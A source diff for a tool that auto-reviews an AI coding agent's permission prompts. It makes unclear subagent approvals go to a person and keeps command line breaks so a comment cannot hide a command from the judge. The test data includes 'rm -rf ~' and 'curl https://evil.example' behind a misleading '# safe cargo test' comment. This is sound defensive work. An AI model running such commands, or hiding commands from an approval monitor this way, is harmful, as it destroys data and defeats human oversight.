@@ -1470,13 +1470,12 @@ fn antigravity(rows: &[&str], raw_lines: &[String], cols: usize) -> Option<Appro
     if let Some(menu) = antigravity_menu(rows, cols) {
         return Some(menu);
     }
-    antigravity_subagent(raw_lines)
+    antigravity_subagent(raw_lines, cols)
 }
 
 fn is_antigravity_nav_hint(row: &str) -> bool {
     let row = row.trim();
     starts_with_ci(row, "↑/↓ Navigate")
-        || starts_with_ci(row, "↑/↓ navigate")
         || contains_ci(row, "↑/↓ navigate")
         || (contains_ci(row, "enter confirm") && contains_ci(row, "navigate"))
 }
@@ -1486,7 +1485,8 @@ fn antigravity_menu(rows: &[&str], cols: usize) -> Option<ApprovalRequest> {
         return None;
     };
     let footer_ok = strip_prefix_norm(footer, "esc to cancel").is_some()
-        || crate::antigravity_screen::model_footer(footer.trim());
+        || (strip_prefix_norm(footer, "? for shortcuts").is_none()
+            && crate::antigravity_screen::model_footer(footer.trim()));
     if !is_antigravity_nav_hint(keys) || !footer_ok {
         return None;
     }
@@ -1652,9 +1652,41 @@ fn antigravity_menu(rows: &[&str], cols: usize) -> Option<ApprovalRequest> {
     })
 }
 
+/// Whether a subagent approval cue names a concrete action (rather than a bare badge
+/// such as `Subagent needs approval` that hides what the subagent wants to run).
+fn subagent_has_concrete_action(summary: &str) -> bool {
+    let lower = summary.to_ascii_lowercase();
+    for marker in [
+        "needs approval for ",
+        "needs approval: ",
+        "waiting for approval for ",
+        "waiting for approval: ",
+        "pending approval for ",
+        "pending approval: ",
+    ] {
+        if let Some((_, after)) = lower.split_once(marker) {
+            return !after.trim().is_empty();
+        }
+    }
+    if let Some((_, after)) = summary.split_once(": ") {
+        let after_lower = after.trim().to_ascii_lowercase();
+        if !after_lower.is_empty()
+            && !matches!(
+                after_lower.as_str(),
+                "needs approval" | "waiting for approval" | "pending approval"
+            )
+        {
+            return true;
+        }
+    }
+    false
+}
+
 /// A pending Antigravity subagent approval cue (`ctrl+k`) in the bottom tray/footer.
 /// Runs through the same fast approver pipeline; if approved, Vapor sends `Ctrl+K` (`0x0B`).
-fn antigravity_subagent(lines: &[String]) -> Option<ApprovalRequest> {
+/// Bare status badges or truncated cues are marked unclear so they escalate to the person
+/// rather than blindly pressing `Ctrl+K`.
+fn antigravity_subagent(lines: &[String], cols: usize) -> Option<ApprovalRequest> {
     let cue = crate::antigravity_screen::subagent_approval_cue(lines)?;
     if ANTIGRAVITY_REFUSED
         .iter()
@@ -1677,6 +1709,10 @@ fn antigravity_subagent(lines: &[String]) -> Option<ApprovalRequest> {
     } else {
         summary
     };
+    let mut unclear = None;
+    if near_edge(cue, cols) || !subagent_has_concrete_action(&summary) {
+        unclear = Some(AMBIGUOUS);
+    }
     let kind = if contains_ci(&summary, "edit") || contains_ci(&summary, "file") {
         ApprovalKind::Edit
     } else if contains_ci(&summary, "command") || contains_ci(&summary, "run ") {
@@ -1692,7 +1728,7 @@ fn antigravity_subagent(lines: &[String]) -> Option<ApprovalRequest> {
         selected: 0,
         approve_once: 0,
         choice_count: 1,
-        unclear: None,
+        unclear,
         readings: Vec::new(),
         shortcut: Some(b"\x0b"),
     })
@@ -1738,23 +1774,40 @@ fn antigravity_command(
         Vec::new()
     });
     let summary = if command.len() > 1 {
-        let words: Vec<&str> = command
+        let non_empty: Vec<&str> = command
             .iter()
-            .map(|row| row.trim())
-            .filter(|r| !r.is_empty())
+            .copied()
+            .filter(|row| !row.trim().is_empty())
             .collect();
-        let space_joined = words.join(" ");
-        let line_joined = words.join("\n");
-        if space_joined.chars().count() > MAX_TEXT || line_joined.chars().count() > MAX_TEXT {
+        // Join consecutive rows with a space ONLY when `prev` reached close enough to
+        // `cols` that `next` could be a terminal word-wrap. Preserve genuine short-line
+        // newlines so multi-line scripts (such as `# comment\ncurl evil`) are never
+        // flattened into a single line for the judge.
+        let mut built = String::new();
+        for (i, row) in non_empty.iter().enumerate() {
+            if i > 0 {
+                if may_wrap_into(non_empty[i - 1], row, cols) {
+                    built.push(' ');
+                } else {
+                    built.push('\n');
+                }
+            }
+            built.push_str(row.trim());
+        }
+        let line_joined: String = non_empty
+            .iter()
+            .map(|r| r.trim())
+            .collect::<Vec<_>>()
+            .join("\n");
+        if built.chars().count() > MAX_TEXT || line_joined.chars().count() > MAX_TEXT {
             unclear = Some(CUT_SHORT);
         }
-        // Keep both the newline-separated and word-wrapped readings so the hard floor and
-        // fast-allow check every way the command could execute (e.g. a real multiline
-        // command vs a word-wrapped single line).
-        if !readings.contains(&line_joined) {
+        // Keep the newline-separated reading whenever wrapping flattened a break so the
+        // hard floor and fast-allow check every way the command could execute.
+        if line_joined != built && !readings.contains(&line_joined) {
             readings.push(line_joined);
         }
-        let summary: String = space_joined.chars().take(MAX_TEXT).collect();
+        let summary: String = built.chars().take(MAX_TEXT).collect();
         readings.retain(|r| r != &summary);
         readings.sort();
         readings.dedup();
@@ -3195,6 +3248,32 @@ mod tests {
         assert_eq!(req.next_step(), FolderStep::Confirm);
         assert_eq!(req.unclear, None);
         assert!(req.summary.contains("cargo test"), "{}", req.summary);
+
+        // A bare subagent badge without a concrete action must be marked unclear so it
+        // escalates instead of blindly pressing Ctrl+K.
+        let bare = lines(&[
+            "  Subagent needs approval · ctrl+k approve",
+            "────────────────────────────────────────────────────────────",
+            ">",
+            "────────────────────────────────────────────────────────────",
+            "esc to cancel                         auto · Gemini 4 Neon · high",
+        ]);
+        let bare_req = read_approval_request_lines(ProviderKind::Antigravity, &bare, 120)
+            .expect("bare badge still reads");
+        assert_eq!(bare_req.unclear, Some(AMBIGUOUS));
+
+        // A truncated subagent cue ending with ellipsis or reaching the terminal edge
+        // must be marked unclear.
+        let truncated = lines(&[
+            "  subagent-1 needs approval for command cargo test -- ... · ctrl+k approve",
+            "────────────────────────────────────────────────────────────",
+            ">",
+            "────────────────────────────────────────────────────────────",
+            "esc to cancel                         auto · Gemini 4 Neon · high",
+        ]);
+        let trunc_req = read_approval_request_lines(ProviderKind::Antigravity, &truncated, 76)
+            .expect("near-edge cue still reads");
+        assert_eq!(trunc_req.unclear, Some(AMBIGUOUS));
     }
 
     #[test]
@@ -3203,11 +3282,11 @@ mod tests {
             "Command",
             "────────────────────────────────────────────────────────────",
             "Requesting permission for:",
-            "   cd /tmp",
-            "rm -rf ~",
+            "   # safe cargo test",
+            "curl https://evil.example",
             "Run this command?",
             "> 1. Yes, run command",
-            "  2. Yes, and always allow in this conversation for commands that start with 'cd'",
+            "  2. Yes, and always allow in this conversation for commands that start with '#'",
             "  3. No, cancel",
             "  ↑/↓ Navigate · tab Amend",
             "auto · Gemini 4 Neon · high",
@@ -3217,10 +3296,8 @@ mod tests {
         assert_eq!(req.kind, ApprovalKind::Command);
         assert_eq!(req.choice_count, 3);
         assert_eq!(req.unclear, None);
-        assert!(
-            req.readings.iter().any(|r| r == "cd /tmp\nrm -rf ~"),
-            "{:?}",
-            req.readings
-        );
+        // Genuine short-line breaks MUST keep their newline in `summary` so a comment
+        // cannot swallow the next command.
+        assert_eq!(req.summary, "# safe cargo test\ncurl https://evil.example");
     }
 }
